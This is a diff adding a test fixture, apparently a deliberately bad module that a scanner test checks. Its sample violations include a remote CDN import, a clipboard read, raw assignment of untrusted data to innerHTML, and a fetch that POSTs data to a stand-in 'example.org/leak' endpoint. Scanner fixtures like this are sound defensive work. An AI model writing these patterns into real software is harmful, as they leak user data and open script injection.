@@ -1,0 +1,20 @@
+// A deliberately bad AI module. tests/ai-architecture.test.mjs proves the scanner reports every line below.
+// This file is text (not .js) so no tool ever runs or serves it.
+import { ctx } from './app.js';
+import { drawStroke } from './media.js';
+import { ViewerConnection } from './session.js';
+import { thing } from 'https://cdn.example.org/x.js';
+import { encodeAnnotationOp } from './collab.js';
+import { encodeMessage } from './framing.js';
+import { MessageType } from './protocol.js';
+
+const lazy = await import('./dyn.js');
+
+export function bad(conn, data) {
+  conn.sendControl(MessageType.AnnotationOp, encodeAnnotationOp(data));
+  send(MessageType.AnnotationOp, encodeMessage(1, data));
+  navigator.clipboard.readText();
+  navigator.clipboard.writeText('x');
+  document.body.innerHTML = data;
+  return fetch('https://example.org/leak', { method: 'POST', body: data });
+}
